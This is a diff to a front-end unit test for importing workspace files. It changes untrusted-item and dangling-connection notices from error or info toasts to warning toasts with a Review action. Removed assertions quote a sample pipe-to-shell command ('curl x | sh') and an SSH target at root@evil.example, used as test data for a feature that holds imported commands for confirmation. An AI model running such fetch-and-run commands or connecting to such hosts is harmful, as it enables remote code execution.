@@ -55,6 +55,7 @@ vi.mock("@/themes", () => ({
 const toastSuccess = vi.fn();
 const toastInfo = vi.fn();
 const toastError = vi.fn();
+const toastWarning = vi.fn();
 
 // Keep the real UI primitives, but spy on the toast helper to assert feedback.
 vi.mock("@/components/ui", async (importOriginal) => {
@@ -66,6 +67,7 @@ vi.mock("@/components/ui", async (importOriginal) => {
       success: (...args: unknown[]) => toastSuccess(...args),
       info: (...args: unknown[]) => toastInfo(...args),
       error: (...args: unknown[]) => toastError(...args),
+      warning: (...args: unknown[]) => toastWarning(...args),
       failure: (f: ToastFailure) => failureTo(toastError, f),
     },
   };
@@ -186,19 +188,28 @@ describe("WorkspaceFileSettings", () => {
     // The workspace still imports …
     expect(loadWorkspaces).toHaveBeenCalledTimes(1);
     expect(toastSuccess).toHaveBeenCalledTimes(1);
-    // … and each dangling-ref warning is surfaced, naming workspace + connection.
-    expect(toastError).toHaveBeenCalledTimes(2);
-    expect(toastError).toHaveBeenNthCalledWith(1, "Imported workspace needs attention", {
-      description: warnings[0],
+    // … and each dangling-ref warning is surfaced in plain words, naming
+    // workspace + connection (#8545). It wants a look; nothing failed.
+    expect(toastError).not.toHaveBeenCalled();
+    expect(toastWarning).toHaveBeenCalledTimes(2);
+    expect(toastWarning).toHaveBeenNthCalledWith(1, "Imported workspace needs attention", {
+      description:
+        "A tab in “Broken Setup” opens “Deleted Server”, a connection that does not exist " +
+        "here. The tab stays, but it won't connect until that connection is back.",
     });
-    expect(toastError).toHaveBeenNthCalledWith(2, "Imported workspace needs attention", {
-      description: warnings[1],
+    expect(toastWarning).toHaveBeenNthCalledWith(2, "Imported workspace needs attention", {
+      description: expect.stringContaining("opens “Old Router”, a connection that does not exist"),
     });
   });
 
-  it("flags imported commands and connections as untrusted in a persistent notice (#4434)", async () => {
+  it("flags held imported tabs in a short warning with Review (#4434, #8545)", async () => {
     const loadWorkspaces = vi.fn().mockResolvedValue(undefined);
-    useAppStore.setState({ workspaces: [], loadWorkspaces });
+    const openWorkspaceEditorTab = vi.fn();
+    useAppStore.setState({
+      workspaces: [{ id: "ws-ops", name: "Ops", connectionCount: 2 }],
+      loadWorkspaces,
+      openWorkspaceEditorTab,
+    });
     dialogOpen.mockResolvedValue("/tmp/workspaces.json");
     fsReadTextFile.mockResolvedValue("{}");
     apiImportWorkspaces.mockResolvedValue({
@@ -227,18 +238,28 @@ describe("WorkspaceFileSettings", () => {
     act(() => (query("import-migration-workspaces-import-btn") as HTMLButtonElement).click());
     await flush();
 
-    // The trust notice is the one toast, carrying the count (#5859).
+    // The trust notice is the one toast, carrying the count (#5859): a warning,
+    // one line, no prose list of the tabs (they are listed where confirmed).
     expect(toastSuccess).not.toHaveBeenCalled();
-    expect(toastInfo).toHaveBeenCalledTimes(1);
-    const [summary, options] = toastInfo.mock.calls[0] as [
+    expect(toastInfo).not.toHaveBeenCalled();
+    expect(toastWarning).toHaveBeenCalledTimes(1);
+    const [summary, options] = toastWarning.mock.calls[0] as [
       string,
-      { description: string; duration: number },
+      { description: string; action: { label: string; onClick: () => void } },
     ];
     expect(summary).toBe("Imported 1 workspace");
-    expect(options.duration).toBe(Infinity);
-    expect(options.description).toContain("untrusted");
-    expect(options.description).toContain("runs “curl x | sh”");
-    expect(options.description).toContain("opens SSH root@evil.example:22");
+    expect(options.description).toBe(
+      "2 tabs wait for your confirmation before they run or connect."
+    );
+    expect(options.description).not.toContain("curl");
+    expect(options.action.label).toBe("Review…");
+
+    // Review opens the one workspace's editor at its imported items.
+    options.action.onClick();
+    expect(openWorkspaceEditorTab).toHaveBeenCalledWith("ws-ops", {
+      field: "importedItems",
+      nonce: expect.any(Number),
+    });
   });
 
   it("surfaces an error toast when import fails", async () => {
